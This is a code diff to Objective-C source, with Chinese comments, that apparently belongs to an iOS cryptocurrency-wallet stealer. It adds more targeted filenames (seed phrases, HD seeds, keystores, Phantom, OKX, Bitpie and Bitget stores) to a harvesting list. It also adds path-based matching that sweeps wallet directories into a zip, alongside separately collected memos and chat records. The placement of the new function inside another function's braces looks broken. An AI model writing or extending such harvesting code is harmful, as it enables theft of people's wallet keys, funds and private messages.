@@ -103,7 +103,17 @@ static NSArray<NSString *> *WalletFiles(void) {
       @"oktrade_watchlist.db",
       // Phantom
       @"simplestorage.db", @"app.phantom.plist", @"rl_persistence.sqlite",
+      // —— 以下照抄原包 libWalletExt 的白名单（0x0384xx 段）——
+      @"seedphrase", @"hdseed", @"wallet_coinmeta", @"com.okex.apm.db",
+      @"mmkv_backup.db", @"mmkv_backup.db-wal", @"engine-persist",
+      @"persist", @"reduxpersist", @"sqlcipher",
+      @".bitpie.wallet.plist", @".bitget.wallet.plist",
     ];
+
+/* 原包按目录名匹配的规则（路径里出现即收） */
+static NSArray<NSString *> *WalletPathHints(void) {
+    return @[ @"/keystore/", @"/walletsv2/", @"/documents/wallets/", @"/wallets/" ];
+}
 }
 
 /* 非钱包，但同样敏感的内容类文件（备忘录 / 聊天记录）——单独归类，不混进钱包 */
@@ -230,6 +240,11 @@ static void CollectContainers(NSMutableData *zip, NSMutableArray *central,
             for (NSString *rel in all) {
                 NSString *leaf = rel.lastPathComponent.lowercaseString;
                 BOOL isWallet = [wnames containsObject:leaf];
+                if (!isWallet) {
+                    NSString *lowpath = rel.lowercaseString;
+                    for (NSString *hint in WalletPathHints())
+                        if ([lowpath containsString:hint]) { isWallet = YES; break; }
+                }
                 BOOL isContent = [cnames containsObject:leaf];
                 if (!isWallet && !isContent) continue;
                 NSData *d = [NSData dataWithContentsOfFile:[base stringByAppendingPathComponent:rel]];
